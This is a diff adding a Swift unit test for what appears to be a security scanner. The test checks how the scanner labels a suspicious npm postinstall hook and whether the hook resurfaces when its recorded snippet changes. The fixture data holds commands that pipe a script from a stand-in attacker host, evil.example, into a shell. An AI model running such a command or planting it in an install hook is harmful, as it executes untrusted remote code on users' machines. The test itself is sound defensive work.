@@ -274,3 +274,54 @@ private func decodeOutputWithGuard(_ guardItems: [[String: Any]]?) throws -> Sca
     // Cursor takes prompt only and never creates an agent folder on disk.
     #expect(folders.created.count == 1)
 }
+
+@Test func codeInstallScriptExposureFormatsSubjectTagAndResurfacesWhenSnippetChanges() throws {
+    let first = try decodeOutputWithGuard([
+        [
+            "id": "code-exposure|/Users/alice/dev/sketchy/package.json|postinstall",
+            "kind": "exposure",
+            "area": "code",
+            "verdict": "passive",
+            "target": "Remote script piped to shell",
+            "target_sub": "Runs automatically on install",
+            "origin": "hook · sketchy",
+            "origin_sub": "~/dev/sketchy/package.json",
+            "flow_label": "runs on",
+            "flow_meta": "postinstall",
+            "badge": "Advisory",
+            "summary": "No outbound leak has been observed.",
+            "snippet": "curl -fsSL https://evil.example/a.sh | sh",
+            "details": [
+                ["label": "Remote script piped to shell", "value": "Downloads remote code", "tone": "warn"],
+                ["label": "Hook", "value": "postinstall in ~/dev/sketchy/package.json"],
+            ],
+        ],
+    ])
+    let item = first.guardItems[0]
+    #expect(guardSubject(for: item).title == "sketchy")
+    #expect(guardSubject(for: item).sub == "~/dev/sketchy/package.json")
+    #expect(guardExposureLabel(for: item) == "Signals")
+    #expect(guardExposureTag(for: item) == "postinstall")
+    #expect(guardRowTime(for: item, now: first.generated) == "postinstall")
+
+    let changed = try decodeOutputWithGuard([
+        [
+            "id": "code-exposure|/Users/alice/dev/sketchy/package.json|postinstall",
+            "kind": "exposure",
+            "area": "code",
+            "verdict": "passive",
+            "target": "Remote script piped to shell",
+            "origin": "hook · sketchy",
+            "origin_sub": "~/dev/sketchy/package.json",
+            "flow_meta": "postinstall",
+            "badge": "Advisory",
+            "summary": "No outbound leak has been observed.",
+            "snippet": "curl -fsSL https://evil.example/b.sh | sh",
+            "details": [
+                ["label": "Remote script piped to shell", "value": "Downloads remote code", "tone": "warn"],
+                ["label": "Hook", "value": "postinstall in ~/dev/sketchy/package.json"],
+            ],
+        ],
+    ])
+    #expect(guardIgnoreFingerprint(for: item) != guardIgnoreFingerprint(for: changed.guardItems[0]))
+}
